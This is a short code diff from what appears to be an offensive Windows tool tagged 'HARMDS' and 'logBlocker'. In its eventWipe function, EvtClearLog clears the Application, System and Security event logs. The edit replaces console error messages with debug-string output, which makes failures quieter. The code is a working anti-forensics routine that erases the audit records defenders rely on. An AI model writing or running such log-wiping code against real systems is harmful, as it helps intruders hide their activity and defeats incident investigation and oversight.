@@ -22,22 +22,19 @@ void eventWipe() {
     if (EvtClearLog(NULL, logName1, backupPath1, 0)) {
         OutputDebugStringW(L"[KD - HARMDS -> logBlocker] Successfully cleared Application Log\n");
     } else {
-        std::wcerr << L"Failed to clear log "
-                   << logName1 << L"." << std::endl;
+        OutputDebugStringW(L"[KD - HARMDS -> logBlocker] Failed to clear Application Log\n");
     }
 
     if (EvtClearLog(NULL, logName2, backupPath2, 0)) {
         OutputDebugStringW(L"[KD - HARMDS -> logBlocker] Successfully cleared System Log\n");
     } else {
-        std::wcerr << L"Failed to clear log "
-                   << logName2 << L"." << std::endl;
+        OutputDebugStringW(L"[KD - HARMDS -> logBlocker] Failed to clear System Log\n");
     }
 
     if (EvtClearLog(NULL, logName3, backupPath3, 0)) {
         OutputDebugStringW(L"[KD - HARMDS -> logBlocker] Successfully cleared Security Log\n");
     } else {
-        std::wcerr << L"Failed to clear log "
-                   << logName3 << L"." << std::endl;
+        OutputDebugStringW(L"[KD - HARMDS -> logBlocker] Failed to clear Security Log\n");
     }
     return;
 }
